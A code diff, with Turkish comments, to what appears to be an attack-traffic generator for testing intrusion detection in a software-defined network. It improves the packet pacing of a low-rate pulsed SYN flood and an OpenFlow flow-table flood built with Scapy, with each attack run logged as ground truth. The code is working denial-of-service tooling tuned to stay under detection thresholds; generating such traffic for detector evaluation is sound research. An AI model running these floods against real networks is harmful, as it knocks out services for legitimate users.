@@ -27,6 +27,7 @@ toplam süre), böylece "ortalama hız meşru trafiğin altında" koşulu ayarla
 
 import argparse
 import os
+import random
 import signal
 import subprocess
 import sys
@@ -69,8 +70,35 @@ def _have(binary):
 
 # ------------------------------------------------------------- Scapy tabanlı
 def _load_scapy():
-    from scapy.all import IP, TCP, RandShort, send  # noqa: N811
-    return IP, TCP, RandShort, send
+    from scapy.all import IP, TCP, conf  # noqa: N811
+    return IP, TCP, conf
+
+
+def paced_send(send_one, make_pkt, rate, count=None, deadline=None,
+               clock=time.time, sleep=time.sleep):
+    """Paketleri `rate` paket/s ile, zaman çizelgesine göre gönderir.
+
+    i. paket başlangıçtan i/rate saniye sonra gider; gönderim maliyeti
+    zamanlamayı kaydırmaz (her paketten sonra sabit uyumak, maliyeti hızdan
+    düşer: eski kod 300 istenince ~95 akış/s gönderiyordu). Geride kalınırsa
+    beklemeden gönderilir. count veya deadline'dan biri dolunca durur.
+    Gönderilen paket sayısını döndürür.
+    """
+    interval = 1.0 / rate
+    start = clock()
+    sent = 0
+    while not _stop["flag"]:
+        if count is not None and sent >= count:
+            break
+        due = start + sent * interval
+        if deadline is not None and due >= deadline:
+            break
+        now = clock()
+        if due > now:
+            sleep(due - now)
+        send_one(make_pkt(sent))
+        sent += 1
+    return sent
 
 
 def attack_syn_pulse(target, attacker_ip, log, dport, rate, pulse, gap, duration):
@@ -79,17 +107,21 @@ def attack_syn_pulse(target, attacker_ip, log, dport, rate, pulse, gap, duration
     rate: darbe sırasında saniyedeki SYN sayısı. Ortalama hız
     rate * pulse / (pulse + gap) olur; meşru trafiğin altında kalacak şekilde seç.
     """
-    IP, TCP, RandShort, send = _load_scapy()
+    IP, TCP, conf = _load_scapy()
+    sock = conf.L3socket()  # bir kez aç; paket başına soket açmak hızı düşürür
     deadline = time.time() + duration
-    inter = 1.0 / rate if rate > 0 else 0.0
     params = {"dport": dport, "rate": rate, "pulse": pulse, "gap": gap}
+
+    def make_pkt(_i):
+        # Her pakette kaynak port değişir; hedef sabit. TCP bayrağı yalnızca SYN.
+        return IP(dst=target) / TCP(sport=random.randint(1024, 65535),
+                                    dport=dport, flags="S")
+
     while time.time() < deadline and not _stop["flag"]:
         ep = log.start(attack_log.SYN_PULSE, attacker_ip, target, params)
         n = max(1, int(pulse * rate))
-        # Her pakette kaynak port değişir; hedef sabit. TCP bayrağı yalnızca SYN.
-        pkt = IP(dst=target) / TCP(sport=RandShort(), dport=dport, flags="S")
-        send(pkt, count=n, inter=inter, verbose=False)
-        log.end(ep)
+        sent = paced_send(sock.send, make_pkt, rate, count=n)
+        log.end(ep, extra_params={"sent": sent})
         # Sessizlik dilimi: onay kuralını (30 s'de 2 tespit) sınayan darbe arası.
         sleep_until = time.time() + gap
         while time.time() < sleep_until and not _stop["flag"]:
@@ -103,23 +135,23 @@ def attack_table_flood(target, attacker_ip, log, rate, duration, ports):
     kontrolcüde PacketIn üretir. Düşük paket hızıyla (rate) çok sayıda yeni akış
     açılır; 1000 kurallık tablo dolunca meşru yeni akışlar kurulamaz.
     """
-    IP, TCP, RandShort, send = _load_scapy()
+    IP, TCP, conf = _load_scapy()
+    sock = conf.L3socket()
     deadline = time.time() + duration
-    inter = 1.0 / rate if rate > 0 else 0.0
     params = {"rate": rate, "ports": ports}
+
+    def make_pkt(i):
+        # Her akış tek paket, hedef port 1..ports arasında döner: kural açılır,
+        # kısa ömürlü olduğu için FlowRemoved ile de telemetriye girer.
+        return IP(dst=target) / TCP(sport=random.randint(1024, 65535),
+                                    dport=i % ports + 1, flags="S")
+
     ep = log.start(attack_log.TABLE_FLOOD, attacker_ip, target, params)
+    sent = 0
     try:
-        dport = 1
-        while time.time() < deadline and not _stop["flag"]:
-            # Her akış tek paket: kural açılır, kısa ömürlü olduğu için
-            # FlowRemoved ile de telemetriye girer.
-            pkt = IP(dst=target) / TCP(sport=RandShort(), dport=dport, flags="S")
-            send(pkt, count=1, verbose=False)
-            dport = dport + 1 if dport < ports else 1
-            if inter:
-                time.sleep(inter)
+        sent = paced_send(sock.send, make_pkt, rate, deadline=deadline)
     finally:
-        log.end(ep)
+        log.end(ep, extra_params={"sent": sent})
 
 
 # ------------------------------------------------------------- hping3 tabanlı
